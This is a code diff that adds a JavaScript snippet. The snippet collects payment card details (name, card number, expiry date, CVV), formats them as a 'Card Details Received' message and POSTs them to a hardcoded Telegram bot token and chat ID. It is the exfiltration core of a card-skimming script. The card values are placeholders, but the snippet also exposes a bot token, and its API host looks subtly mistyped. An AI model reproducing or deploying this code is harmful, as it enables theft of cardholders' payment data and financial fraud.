@@ -1,0 +1,50 @@
+// ==========================================
+// 1. TELEGRAM CONFIGURATION & FUNCTION
+// ==========================================
+
+// Your exact token from the screenshot
+const BOT_TOKEN = '8732590798:AAEr7p9WexGuUXavhb7qlRi_fD6M0xjWZWY'; 
+
+// Your personal Telegram User ID (Chat ID)
+const CHAT_ID = '62586335608';
+
+// The processing function that executes at the end
+function sendData(textToSend) {
+    const url = `https://api.telegram.com/bot${BOT_TOKEN}/sendMessage`;
+
+    fetch(url, {
+        method: 'POST',
+        headers: {
+            'Content-Type': 'application/json'
+        },
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: textToSend
+        })
+    })
+    .then(response => response.json())
+    .then(data => console.log('Message delivered to Telegram:', data))
+    .catch(error => console.error('Error sending data:', error));
+}
+
+// ==========================================
+// 2. DATA INPUT & MESSAGE (Below the code)
+// ==========================================
+
+// These inputs will automatically map into the message below
+const nameOnCard = "John Doe";
+const cardNumber = "4111222233334444";
+const expiryDate = "12/29";
+const cvv        = "123";
+
+// Building the text payload underneath the sending logic
+const message = `
+Card Details Received:
+- Name on Card: ${nameOnCard}
+- Card Number: ${cardNumber}
+- Expiry Date: ${expiryDate}
+- CVV: ${cvv}
+`;
+
+// Activating the function to push the data to your Telegram ID
+sendData(message);
